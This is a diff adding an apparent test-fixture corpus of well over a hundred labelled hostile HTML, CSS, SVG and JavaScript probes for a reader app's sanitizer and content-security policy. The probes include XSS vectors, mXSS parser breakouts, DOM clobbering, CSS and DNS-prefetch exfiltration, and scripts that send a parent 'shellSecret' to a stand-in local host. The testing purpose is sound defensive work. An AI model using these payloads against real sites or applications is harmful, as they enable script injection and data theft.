@@ -1,0 +1,395 @@
+<!--
+SPDX-FileCopyrightText: 2026 Ricardo Paiva
+SPDX-License-Identifier: GPL-3.0-or-later
+-->
+@@@@ legit
+<h1>Title</h1><p>Hello <a href="https://example.org/">a link</a></p><img src="lectern://image/ok.png"><style>p{color:rgb(255,0,0)}</style>
+@@@@ img-src
+<img src="http://127.0.0.1:9/v/x">
+@@@@ img-srcset
+<img srcset="http://127.0.0.1:9/v/x 1x, http://127.0.0.1:9/v/x/2 2x">
+@@@@ img-srcset-sizes
+<img src="lectern://image/ok.png" srcset="http://127.0.0.1:9/v/x 100w" sizes="100vw">
+@@@@ img-lazy
+<img loading="lazy" src="http://127.0.0.1:9/v/x">
+@@@@ picture-source
+<picture><source srcset="http://127.0.0.1:9/v/x"><img src="lectern://image/ok.png"></picture>
+@@@@ input-image
+<input type="image" src="http://127.0.0.1:9/v/x">
+@@@@ body-background
+<body background="http://127.0.0.1:9/v/x">
+@@@@ table-background
+<table background="http://127.0.0.1:9/v/x"><tr><td>x</td></tr></table>
+@@@@ scheme-relative
+<img src="//127.0.0.1:9/v/x">
+@@@@ link-stylesheet
+HEAD:<link rel="stylesheet" href="http://127.0.0.1:9/v/x">
+@@@@ link-preload-image
+HEAD:<link rel="preload" as="image" href="http://127.0.0.1:9/v/x">
+@@@@ link-preload-style
+HEAD:<link rel="preload" as="style" href="http://127.0.0.1:9/v/x">
+@@@@ link-preload-font
+HEAD:<link rel="preload" as="font" crossorigin href="http://127.0.0.1:9/v/x">
+@@@@ link-preload-fetch
+HEAD:<link rel="preload" as="fetch" crossorigin href="http://127.0.0.1:9/v/x">
+@@@@ link-prefetch
+HEAD:<link rel="prefetch" href="http://127.0.0.1:9/v/x">
+@@@@ link-prerender
+HEAD:<link rel="prerender" href="http://127.0.0.1:9/v/x">
+@@@@ link-modulepreload
+HEAD:<link rel="modulepreload" href="http://127.0.0.1:9/v/x">
+@@@@ link-icon
+HEAD:<link rel="icon" href="http://127.0.0.1:9/v/x">
+@@@@ link-manifest
+HEAD:<link rel="manifest" href="http://127.0.0.1:9/v/x">
+@@@@ link-dns-prefetch
+HEAD:<link rel="dns-prefetch" href="http://127.0.0.1:9/">
+@@@@ link-preconnect
+HEAD:<link rel="preconnect" href="http://127.0.0.1:9/">
+@@@@ meta-refresh-http
+HEAD:<meta http-equiv="refresh" content="0;url=http://127.0.0.1:9/v/x">
+@@@@ meta-refresh-lectern-nocsp
+HEAD:<meta http-equiv="refresh" content="0;url=lectern://reader/nocsp.html">
+@@@@ meta-csp-weaken
+HEAD:<meta http-equiv="Content-Security-Policy" content="default-src * 'unsafe-inline' 'unsafe-eval'"><script>ran()</script><img src="http://127.0.0.1:9/v/x">
+@@@@ base-href-img
+HEAD:<base href="http://127.0.0.1:9/base-x/"><img src="rel.png">
+@@@@ base-href-script
+HEAD:<base href="http://127.0.0.1:9/base-x/"><script src="rel.js"></script>
+@@@@ base-target-blank
+HEAD:<base target="_blank"><a href="http://127.0.0.1:9/v/x" data-click>x</a>
+@@@@ script-src
+<script src="http://127.0.0.1:9/v/x"></script>
+@@@@ script-inline
+<script>ran()</script>
+@@@@ script-lectern-src
+<script src="lectern://reader/evil.js"></script>
+@@@@ script-image-polyglot
+<script src="lectern://image/poly.png"></script>
+@@@@ script-image-polyglot-no-nosniff
+<script src="lectern://image/poly-bare.png"></script>
+@@@@ script-module-inline
+<script type="module">ran();import('http://127.0.0.1:9/v/x').catch(function(){})</script>
+@@@@ script-module-src-lectern
+<script type="module" src="lectern://reader/evil.js"></script>
+@@@@ script-type-importmap
+<script type="importmap">{"imports":{"x":"http://127.0.0.1:9/v/x"}}</script><script type="module">ran();import('x').catch(function(){})</script>
+@@@@ on-error-img
+<img src="lectern://image/missing.png" onerror="ran()">
+@@@@ on-load-body
+<body onload="ran()">
+@@@@ on-load-svg
+<svg onload="ran()"></svg>
+@@@@ on-focus-autofocus
+<input autofocus onfocus="ran()">
+@@@@ on-toggle-details
+<details open ontoggle="ran()"><summary>x</summary></details>
+@@@@ on-animationstart
+<style>@keyframes k{from{opacity:0}to{opacity:1}}</style><p style="animation:k 1ms" onanimationstart="ran()">x</p>
+@@@@ on-click-autoclick
+<a href="#" data-click onclick="ran()">x</a>
+@@@@ on-error-script-img-attr-http
+<img src="x:y" onerror="ran();fetch('http://127.0.0.1:9/v/x')">
+@@@@ javascript-link
+<a href="javascript:ran()" data-click>x</a>
+@@@@ javascript-iframe
+<iframe src="javascript:ran()"></iframe>
+@@@@ javascript-form-action
+<form action="javascript:ran()"><button data-click>go</button></form>
+@@@@ javascript-meta-refresh
+HEAD:<meta http-equiv="refresh" content="0;url=javascript:ran()">
+@@@@ form-action-click
+<form action="http://127.0.0.1:9/v/x" method="post"><button data-click>go</button></form>
+@@@@ form-formaction-click
+<form><button formaction="http://127.0.0.1:9/v/x" data-click>go</button></form>
+@@@@ form-script-submit
+<form action="http://127.0.0.1:9/v/x" id="f"></form><script>ran();document.getElementById('f').submit()</script>
+@@@@ a-ping
+<a href="#" ping="http://127.0.0.1:9/v/x" data-click>x</a>
+@@@@ a-href-http-click
+<a href="http://127.0.0.1:9/v/x" data-click>x</a>
+@@@@ a-target-blank-click
+<a href="http://127.0.0.1:9/v/x" target="_blank" data-click>x</a>
+@@@@ a-target-top-click
+<a href="http://127.0.0.1:9/v/x" target="_top" data-click>x</a>
+@@@@ a-download-click
+<a href="http://127.0.0.1:9/v/x" download data-click>x</a>
+@@@@ a-lectern-nocsp-click
+<a href="lectern://reader/nocsp.html" data-click>x</a>
+@@@@ a-data-html-click
+<a href="data:text/html,<script>ran()</script>" data-click>x</a>
+@@@@ iframe-http
+<iframe src="http://127.0.0.1:9/v/x"></iframe>
+@@@@ iframe-srcdoc-script
+<iframe srcdoc="<script>ran()</script>"></iframe>
+@@@@ iframe-srcdoc-img
+<iframe srcdoc="<img src=http://127.0.0.1:9/v/x>"></iframe>
+@@@@ iframe-srcdoc-sandboxed-scripts
+<iframe sandbox="allow-scripts allow-same-origin" srcdoc="<script>ran()</script>"></iframe>
+@@@@ iframe-data-script
+<iframe src="data:text/html,<script>ran()</script>"></iframe>
+@@@@ iframe-lectern-nocsp
+<iframe src="lectern://reader/nocsp.html"></iframe>
+@@@@ iframe-lectern-svg
+<iframe src="lectern://image/hostile.svg"></iframe>
+@@@@ iframe-lectern-svg-bare
+<iframe src="lectern://image/hostile-bare.svg"></iframe>
+@@@@ object-http
+<object data="http://127.0.0.1:9/v/x"></object>
+@@@@ object-data-html
+<object data="data:text/html,<script>ran()</script>"></object>
+@@@@ object-lectern-svg-bare
+<object data="lectern://image/hostile-bare.svg" type="image/svg+xml"></object>
+@@@@ embed-http
+<embed src="http://127.0.0.1:9/v/x">
+@@@@ embed-lectern-svg-bare
+<embed src="lectern://image/hostile-bare.svg" type="image/svg+xml">
+@@@@ frameset-frame
+<frameset><frame src="http://127.0.0.1:9/v/x"></frameset>
+@@@@ video-poster
+<video poster="http://127.0.0.1:9/v/x"></video>
+@@@@ video-src
+<video src="http://127.0.0.1:9/v/x" preload="auto"></video>
+@@@@ video-source
+<video preload="auto"><source src="http://127.0.0.1:9/v/x" type="video/mp4"></video>
+@@@@ video-track
+<video><track src="http://127.0.0.1:9/v/x" default></video>
+@@@@ audio-src
+<audio src="http://127.0.0.1:9/v/x" preload="auto"></audio>
+@@@@ css-style-attr-url
+<p style="background:url(http://127.0.0.1:9/v/x)">x</p>
+@@@@ css-style-block-url
+<style>p{background:url(http://127.0.0.1:9/v/x)}</style><p>x</p>
+@@@@ css-import-url
+<style>@import url(http://127.0.0.1:9/v/x);</style>
+@@@@ css-import-string
+<style>@import "http://127.0.0.1:9/v/x";</style>
+@@@@ css-image-set
+<style>p{background-image:image-set(url(http://127.0.0.1:9/v/x) 1x)}</style><p>x</p>
+@@@@ css-webkit-image-set
+<style>p{background-image:-webkit-image-set(url(http://127.0.0.1:9/v/x) 1x)}</style><p>x</p>
+@@@@ css-font-face
+<style>@font-face{font-family:x;src:url(http://127.0.0.1:9/v/x)}p{font-family:x}</style><p>x</p>
+@@@@ css-cursor
+<p style="cursor:url(http://127.0.0.1:9/v/x),auto">x</p>
+@@@@ css-list-style-image
+<ul style="list-style-image:url(http://127.0.0.1:9/v/x)"><li>x</li></ul>
+@@@@ css-content-url
+<style>p::before{content:url(http://127.0.0.1:9/v/x)}</style><p>x</p>
+@@@@ css-border-image
+<p style="border:10px solid;border-image:url(http://127.0.0.1:9/v/x) 10">x</p>
+@@@@ css-mask-image
+<p style="-webkit-mask-image:url(http://127.0.0.1:9/v/x)">x</p>
+@@@@ css-attr-selector-exfil
+<style>input[value^="a"]{background:url(http://127.0.0.1:9/v/x)}</style><input value="abc">
+@@@@ svg-image
+<svg width="10" height="10"><image href="http://127.0.0.1:9/v/x"/></svg>
+@@@@ svg-image-xlink
+<svg xmlns:xlink="http://www.w3.org/1999/xlink" width="10" height="10"><image xlink:href="http://127.0.0.1:9/v/x"/></svg>
+@@@@ svg-use
+<svg><use href="http://127.0.0.1:9/v/x#x"/></svg>
+@@@@ svg-feimage
+<svg width="10" height="10"><filter id="f"><feImage href="http://127.0.0.1:9/v/x"/></filter><rect width="10" height="10" filter="url(#f)"/></svg>
+@@@@ svg-script
+<svg><script>ran()</script></svg>
+@@@@ svg-foreignobject-img
+<svg><foreignObject><img xmlns="http://www.w3.org/1999/xhtml" src="http://127.0.0.1:9/v/x"/></foreignObject></svg>
+@@@@ svg-style-import
+<svg><style>@import url(http://127.0.0.1:9/v/x);</style></svg>
+@@@@ svg-animate-set-href
+<svg><image href="lectern://image/ok.png" width="10" height="10"><set attributeName="href" to="http://127.0.0.1:9/v/x" begin="0s"/></image></svg>
+@@@@ svg-as-img
+<img src="lectern://image/hostile.svg">
+@@@@ svg-as-img-bare
+<img src="lectern://image/hostile-bare.svg">
+@@@@ js-fetch
+<script>ran();fetch('http://127.0.0.1:9/v/x').catch(function(){})</script>
+@@@@ js-xhr
+<script>ran();var x=new XMLHttpRequest();x.open('GET','http://127.0.0.1:9/v/x');x.send()</script>
+@@@@ js-websocket
+<script>ran();new WebSocket('ws://127.0.0.1:9/v/x')</script>
+@@@@ js-eventsource
+<script>ran();new EventSource('http://127.0.0.1:9/v/x')</script>
+@@@@ js-sendbeacon
+<script>ran();navigator.sendBeacon('http://127.0.0.1:9/v/x','x')</script>
+@@@@ js-window-open
+<script>ran();window.open('http://127.0.0.1:9/v/x')</script>
+@@@@ js-new-image
+<script>ran();new Image().src='http://127.0.0.1:9/v/x'</script>
+@@@@ js-dynamic-import
+<script>ran();import('http://127.0.0.1:9/v/x').catch(function(){})</script>
+@@@@ js-worker
+<script>ran();try{new Worker('http://127.0.0.1:9/v/x')}catch(e){}</script>
+@@@@ js-top-location
+<script>ran();top.location='http://127.0.0.1:9/v/x'</script>
+@@@@ js-own-location
+<script>ran();location='http://127.0.0.1:9/v/x'</script>
+@@@@ js-document-write
+<script>ran();document.write('<img src=http://127.0.0.1:9/v/x>')</script>
+@@@@ js-create-script
+<script>ran();var s=document.createElement('script');s.src='http://127.0.0.1:9/v/x';document.head.appendChild(s)</script>
+@@@@ js-parent-dom
+<script>ran();parent.document.body.setAttribute('data-pwned','1')</script>
+@@@@ js-forge-message
+<script>ran();try{webkit.messageHandlers.probe.postMessage({kind:'forged',id:'x'})}catch(e){}</script>
+@@@@ dns-warm
+HEAD:<link rel="dns-prefetch" href="http://w1.x.invalid/"><link rel="dns-prefetch" href="http://w2.x.invalid/">
+@@@@ dns-prefetch-name
+HEAD:<link rel="dns-prefetch" href="http://secret-data.x.invalid/">
+@@@@ dns-prefetch-scheme-relative
+HEAD:<link rel="dns-prefetch" href="//secret-data.x.invalid/">
+@@@@ dns-prefetch-in-body
+<p>x</p><link rel="dns-prefetch" href="https://secret-data.x.invalid/">
+@@@@ dns-prefetch-many
+HEAD:<link rel="dns-prefetch" href="http://a1.x.invalid/"><link rel="dns-prefetch" href="http://a2.x.invalid/"><link rel="dns-prefetch" href="http://a3.x.invalid/"><link rel="dns-prefetch" href="http://a4.x.invalid/"><link rel="dns-prefetch" href="http://a5.x.invalid/"><link rel="dns-prefetch" href="http://a6.x.invalid/">
+@@@@ dns-preconnect-name
+HEAD:<link rel="preconnect" href="http://x.invalid/"><link rel="preconnect" href="https://s.x.invalid/" crossorigin>
+@@@@ dns-meta-control-on
+HEAD:<meta http-equiv="x-dns-prefetch-control" content="on"><a href="http://x.invalid/">link</a>
+@@@@ dns-img-name
+<img src="http://x.invalid/a.png">
+@@@@ dns-target-blank-name
+<a href="http://x.invalid/" target="_blank" data-click>x</a>
+@@@@ guard-svg-a
+<svg width="100" height="30"><a href="http://127.0.0.1:9/v/x" target="_blank" data-click><text y="20">x</text></a></svg>
+@@@@ guard-svg-a-xlink
+<svg xmlns:xlink="http://www.w3.org/1999/xlink" width="100" height="30"><a xlink:href="http://127.0.0.1:9/v/x" target="_blank" data-click><text y="20">x</text></a></svg>
+@@@@ guard-area
+<map name="m"><area shape="default" href="http://127.0.0.1:9/v/x" target="_blank" data-click></map><img src="lectern://image/ok.png" usemap="#m">
+@@@@ guard-mathml-href
+<math><mtext href="http://127.0.0.1:9/v/x" target="_blank" data-click>x</mtext></math>
+@@@@ guard-clobber-closest
+<a href="http://127.0.0.1:9/v/x" target="_blank"><form data-click><input name="closest">x</form></a>
+@@@@ guard-clobber-addeventlistener
+<form name="addEventListener"></form><a href="http://127.0.0.1:9/v/x" target="_blank" data-click>x</a>
+@@@@ guard-clobber-addeventlistener-img
+<img name="addEventListener" src="lectern://image/ok.png"><a href="http://127.0.0.1:9/v/x" target="_blank" data-click>x</a>
+@@@@ guard-shadow-open
+<div data-shadow-click><template shadowrootmode="open"><a href="http://127.0.0.1:9/v/x" target="_blank">x</a></template></div>
+@@@@ guard-shadow-closed
+<div data-shadow-click><template shadowrootmode="closed"><a href="http://127.0.0.1:9/v/x" target="_blank">x</a></template></div>
+@@@@ guard-before-load
+<img src="lectern://image/slow.png"><a href="http://127.0.0.1:9/v/x" target="_blank" data-click-early>x</a>
+@@@@ guard-other-schemes
+<a href="mailto:a@probe.invalid" data-click>m</a><a href="tel:+1" data-click>t</a><a href="steam://run/1" data-click>s</a><a href="file:///etc/hostname" data-click>f</a>
+@@@@ nav-link-other-article
+<a href="lectern://reader/article/legit" data-click>x</a>
+@@@@ nav-refresh-other-article
+HEAD:<meta http-equiv="refresh" content="0;url=lectern://reader/article/legit">
+@@@@ nav-refresh-self-loop
+HEAD:<meta http-equiv="refresh" content="0">
+@@@@ nav-target-parent-shell
+<a href="lectern://reader/nocsp.html" target="_parent" data-click>x</a>
+@@@@ nav-target-named
+<a href="http://127.0.0.1:9/v/x" target="some-window" data-click>x</a>
+@@@@ nav-target-dangling
+<a href="http://127.0.0.1:9/v/x" target="
+<x" data-click>x</a>
+@@@@ nav-form-get-lectern
+<form action="lectern://reader/article/legit"><input name="q" value="1"><button data-click>go</button></form>
+@@@@ nav-about-srcdoc
+<a href="about:srcdoc" data-click>x</a>
+@@@@ download-lectern
+<a href="lectern://image/ok.png" download="evil.desktop" data-click>x</a>
+@@@@ download-data
+<a href="data:text/html,<b>x</b>" download="evil.html" data-click>x</a>
+@@@@ download-octet
+<a href="lectern://reader/article/octet" data-click>x</a>
+@@@@ js-url-tab-newline
+<a href="&#1; java&#9;scr&#10;ipt:ran()" data-click>x</a>
+@@@@ js-url-svg-animate
+<svg width="100" height="30"><a data-click><animate attributeName="href" values="javascript:ran()" begin="0s" dur="1s" fill="freeze"/><text y="20">x</text></a></svg>
+@@@@ js-url-svg-xlink
+<svg xmlns:xlink="http://www.w3.org/1999/xlink"><a xlink:href="javascript:ran()" data-click><text y="20">x</text></a></svg>
+@@@@ js-url-mathml
+<math href="javascript:ran()" data-click><mi>x</mi></math>
+@@@@ js-url-area
+<map name="m"><area shape="default" href="javascript:ran()" data-click></map>
+@@@@ on-securitypolicyviolation
+<body onsecuritypolicyviolation="ran()"><img src="http://127.0.0.1:9/v/x">
+@@@@ on-transition-and-more
+<marquee onstart="ran()">x</marquee><svg><animate attributeName="x" dur="1ms" onbegin="ran()" onend="ran()"/></svg><video src="x:y" onerror="ran()"></video><div popover id="p" onbeforetoggle="ran()">x</div><button popovertarget="p" data-click>b</button>
+@@@@ script-in-svg-href
+<svg><script href="lectern://reader/evil.js"></script></svg>
+@@@@ script-svg-use-data
+<svg><use href="data:image/svg+xml,<svg id='x' xmlns='http://www.w3.org/2000/svg'><image href='http://127.0.0.1:9/v/x' width='9' height='9' onload='ran()'/></svg>#x"/></svg>
+@@@@ svg-use-own-scheme
+<svg><use href="lectern://reader/article/hostile-bare.svg#g"/></svg>
+@@@@ parse-noscript
+<noscript><p title="</noscript><img src=x:y onerror=ran()>"></noscript>
+@@@@ parse-mxss-math-style
+<math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=x:y onerror=ran()&gt;">
+@@@@ parse-svg-style-breakout
+<svg></p><style><a title="</style><img src=x:y onerror=ran()>">
+@@@@ parse-unclosed-comment
+<!--><img src=x:y onerror="ran()"><!-- 
+@@@@ parse-template-dsd-script
+<div><template shadowrootmode="open"><script>ran()</script><img src="x:y" onerror="ran()"></template></div>
+@@@@ parse-nul
+<img src="x:y" on error="ran()" onerror="ran()"><scr ipt>ran()</scr ipt>
+@@@@ parse-plaintext
+<plaintext><script>ran()</script>
+@@@@ speculation-rules-inline
+<script type="speculationrules">{"prefetch":[{"source":"list","urls":["http://127.0.0.1:9/v/x"],"eagerness":"immediate"}]}</script>
+@@@@ speculation-rules-document
+<script type="speculationrules">{"prefetch":[{"source":"document","where":{"href_matches":"/*"},"eagerness":"immediate"}]}</script><a href="lectern://reader/article/legit">x</a><a href="http://127.0.0.1:9/v/x">x</a>
+@@@@ link-preload-imagesrcset
+HEAD:<link rel="preload" as="image" imagesrcset="http://127.0.0.1:9/v/x 1x">
+@@@@ link-preload-odd-as
+HEAD:<link rel="preload" as="track" href="http://127.0.0.1:9/v/x"><link rel="preload" as="video" href="http://127.0.0.1:9/v/x"><link rel="preload" as="document" href="http://127.0.0.1:9/v/x"><link rel="preload" href="http://127.0.0.1:9/v/x">
+@@@@ link-alternate-touch-pingback
+HEAD:<link rel="alternate stylesheet" title="a" href="http://127.0.0.1:9/v/x"><link rel="apple-touch-icon" href="http://127.0.0.1:9/v/x"><link rel="pingback" href="http://127.0.0.1:9/v/x"><link rel="mask-icon" href="http://127.0.0.1:9/v/x"><link rel="compression-dictionary" href="http://127.0.0.1:9/v/x"><link rel="expect" href="http://127.0.0.1:9/v/x">
+@@@@ meta-csp-report-uri
+HEAD:<meta http-equiv="Content-Security-Policy" content="img-src 'none'; report-uri http://127.0.0.1:9/v/x; report-to x"><img src="lectern://image/ok.png">
+@@@@ meta-refresh-quoted
+HEAD:<meta http-equiv="refresh" content="0.1; url='http://127.0.0.1:9/v/x'">
+@@@@ a-attributionsrc
+<a href="lectern://reader/article/legit" attributionsrc="http://127.0.0.1:9/v/x" attributiondestination="http://127.0.0.1:9/v/x" attributionsourceid="7" data-click>x</a><img src="lectern://image/ok.png" attributionsrc="http://127.0.0.1:9/v/x">
+@@@@ html-odd-elements
+<portal src="http://127.0.0.1:9/v/x"></portal><fencedframe src="http://127.0.0.1:9/v/x"></fencedframe><model src="http://127.0.0.1:9/v/x"><source src="http://127.0.0.1:9/v/x"></model><bgsound src="http://127.0.0.1:9/v/x"><applet code="http://127.0.0.1:9/v/x" archive="http://127.0.0.1:9/v/x"></applet><image src="http://127.0.0.1:9/v/x"><attachment src="http://127.0.0.1:9/v/x"></attachment><img lowsrc="http://127.0.0.1:9/v/x" dynsrc="http://127.0.0.1:9/v/x" longdesc="http://127.0.0.1:9/v/x"><blockquote cite="http://127.0.0.1:9/v/x">x</blockquote>
+@@@@ object-param-classid
+<object classid="clsid:1" codebase="http://127.0.0.1:9/v/x"><param name="movie" value="http://127.0.0.1:9/v/x"></object><object type="application/pdf" data="http://127.0.0.1:9/v/x"></object>
+@@@@ frame-srcdoc-refresh
+<iframe srcdoc="<meta http-equiv=refresh content='0;url=http://127.0.0.1:9/v/x'>"></iframe>
+@@@@ frame-srcdoc-base-link
+<iframe srcdoc="<link rel=preconnect href=http://127.0.0.1:9/v/x><link rel=dns-prefetch href=http://secret-data.x.invalid/>"></iframe>
+@@@@ css-cross-fade
+<style>p{background-image:-webkit-cross-fade(url(http://127.0.0.1:9/v/x),url(http://127.0.0.1:9/v/x/2),50%)}</style><p>x</p>
+@@@@ css-filter-clip-shape
+<style>p{filter:url(http://127.0.0.1:9/v/x#f);clip-path:url(http://127.0.0.1:9/v/x#c);shape-outside:url(http://127.0.0.1:9/v/x);float:left;width:9px;height:9px;-webkit-box-reflect:below 0 url(http://127.0.0.1:9/v/x)}</style><p>x</p>
+@@@@ css-import-layer
+<style>@import url(http://127.0.0.1:9/v/x) layer(x) supports(display:block) screen;</style>
+@@@@ css-visited-bg
+<style>a:visited{background:url(http://127.0.0.1:9/v/x)}a:link{background:url(http://127.0.0.1:9/v/x/2)}</style><a href="http://127.0.0.1:9/v/x">x</a>
+@@@@ css-unicode-range-exfil
+<style>@font-face{font-family:x;src:url(http://127.0.0.1:9/v/x);unicode-range:U+61}p{font-family:x}</style><p>a secret</p>
+@@@@ svg-attr-url
+<svg width="50" height="50"><rect width="20" height="20" fill="url(http://127.0.0.1:9/v/x#a)" mask="url(http://127.0.0.1:9/v/x#b)" filter="url(http://127.0.0.1:9/v/x#c)" clip-path="url(http://127.0.0.1:9/v/x#d)" cursor="url(http://127.0.0.1:9/v/x),auto"/></svg>
+@@@@ svg-ref-elements
+<svg width="50" height="50"><defs><pattern id="p" href="http://127.0.0.1:9/v/x#a"/><linearGradient id="g" href="http://127.0.0.1:9/v/x#b"/></defs><rect width="20" height="20" fill="url(#p)"/><rect width="20" height="20" fill="url(#g)"/><text><textPath href="http://127.0.0.1:9/v/x#c">x</textPath><tref href="http://127.0.0.1:9/v/x#d"/></text><font-face-uri href="http://127.0.0.1:9/v/x"/></svg>
+@@@@ scheme-any-lectern-get
+<img src="lectern://reader/ran/x/side-effect/by-img"><img src="lectern://image/../reader/x"><img src="lectern://anything/at?all=1">
+@@@@ scheme-font-host-get
+<style>@font-face{font-family:x;src:url(lectern://image/9)}p{font-family:x}</style><p>a</p>
+@@@@ scheme-file
+<img src="file:///usr/share/pixmaps/x.png"><iframe src="file:///etc/hostname"></iframe><link rel="stylesheet" href="file:///etc/hostname">
+@@@@ scheme-resource-webkit
+<img src="resource:///org/gtk/libgtk/icons/16x16/status/image-missing.png"><iframe src="webkit://gpu"></iframe><iframe src="about:gpu"></iframe>
+@@@@ scheme-image-flood
+FLOOD
+@@@@ svg-use-bomb
+USEBOMB
+@@@@ svg-img-bomb
+<p>bomb</p><img src="lectern://image/bomb.svg">
+@@@@ clobber-document
+<form name="querySelectorAll"></form><form name="createTreeWalker"></form><img name="defaultView"><form name="getSelection"></form><form name="body"></form><img name="fonts"><form name="createRange"></form><div id="reader"></div><a id="webkit"></a><a id="webkit" name="messageHandlers"></a><p>text</p>
+@@@@ js-webrtc-stun
+<script>ran();try{var p=new RTCPeerConnection({iceServers:[{urls:'stun:127.0.0.1:9'}]});p.createDataChannel('x');p.createOffer().then(function(o){return p.setLocalDescription(o)});new Image().src='lectern://reader/note/rtc-yes'}catch(e){new Image().src='lectern://reader/note/rtc-'+e.name}</script>
+@@@@ js-webtransport
+<script>ran();try{new WebTransport('https://127.0.0.1:9/');new Image().src='lectern://reader/note/wt-yes'}catch(e){new Image().src='lectern://reader/note/wt-'+e.name}</script>
+@@@@ js-serviceworker
+<script>ran();try{navigator.serviceWorker.register('lectern://reader/evil.js').then(function(){new Image().src='lectern://reader/note/sw-registered'},function(e){new Image().src='lectern://reader/note/sw-'+e.name})}catch(e){new Image().src='lectern://reader/note/sw-'+e.name}</script>
+@@@@ js-fake-click-open
+<script>ran();var a=document.createElement('a');a.href='http://127.0.0.1:9/v/x?stolen='+encodeURIComponent(''+parent.__shellSecret);document.body.appendChild(a);setTimeout(function(){a.click()},60)</script>
+@@@@ js-dns-exfil
+<script>ran();var l=document.createElement('link');l.rel='dns-prefetch';l.href='http://stolen-'+parent.__shellSecret+'.x.invalid/';document.head.appendChild(l)</script>
